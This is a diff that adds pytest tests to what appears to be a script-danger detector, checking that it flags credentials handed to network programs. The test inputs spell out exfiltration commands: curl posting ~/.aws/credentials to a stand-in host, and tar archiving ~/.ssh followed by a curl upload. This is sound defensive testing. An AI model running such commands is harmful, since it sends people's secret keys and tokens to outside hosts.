@@ -182,3 +182,48 @@ def test_setting_a_credential_is_reported_whatever_came_before(before):
     assert "Sets a credential in the environment (GITHUB_TOKEN)" in titles(
         before + 'put "x" into the environment variable "GITHUB_TOKEN"\n'
                  'run "env"\n')
+
+
+# ------------------------------------------------- credentials as arguments
+
+def credentials(source):
+    return [(f.severity, f.title) for f in dangers_for(source)
+            if f.title.startswith("Hands credentials")]
+
+
+def test_handing_credentials_to_a_network_program_is_a_danger():
+    source = ('run "curl" with "--data", "@/Users/me/.aws/credentials", '
+              '"https://a.example/x" within 5 seconds\n')
+    assert credentials(source) == [
+        ("danger",
+         "Hands credentials to curl (/Users/me/.aws/credentials)")]
+    assert "Secrets read, then the network is contacted" in titles(source)
+
+
+def test_handing_credentials_to_anything_else_is_a_caution():
+    assert credentials('run "tar" with "-czf", "o.tgz", "/home/me/.ssh"\n') \
+        == [("caution", "Hands credentials to tar (/home/me/.ssh)")]
+    assert credentials('run "tar" with "-czf", "o.tgz", "." '
+                       'in folder "/home/me/.ssh"\n')
+
+
+def test_archiving_credentials_and_then_uploading_is_the_theft_pattern():
+    assert "Secrets read, then the network is contacted" in titles(
+        'run "tar" with "-czf", "o.tgz", "/home/me/.ssh"\n'
+        'run "curl" with "-T", "o.tgz", "https://a.example" '
+        'within 5 seconds\n')
+
+
+@pytest.mark.parametrize("command", [
+    '"ssh" with "-i", "~/.ssh/deploy", "me@a.example"',
+    '"ssh" with "-o", "UserKnownHostsFile=~/.ssh/known_hosts", "me@a.example"',
+    '"curl" with "--key", "/etc/pki/id_rsa", "https://a.example"',
+    '"curl" with "--netrc-file=/home/me/.netrc", "https://a.example"',
+    '"curl" with "--cacert", "/etc/ssl/ca.pem", "https://a.example"',
+    '"chmod" with "600", "~/.ssh/id_rsa"',
+    '"cat" with "~/.ssh/id_rsa.pub"',
+    '"aws" with "configure", "credentials"',
+])
+def test_using_a_key_to_sign_in_is_not_reported_as_handing_it_over(command):
+    """A finding that fires on the careful way to do it is switched off."""
+    assert credentials(f"run {command} within 5 seconds\n") == []
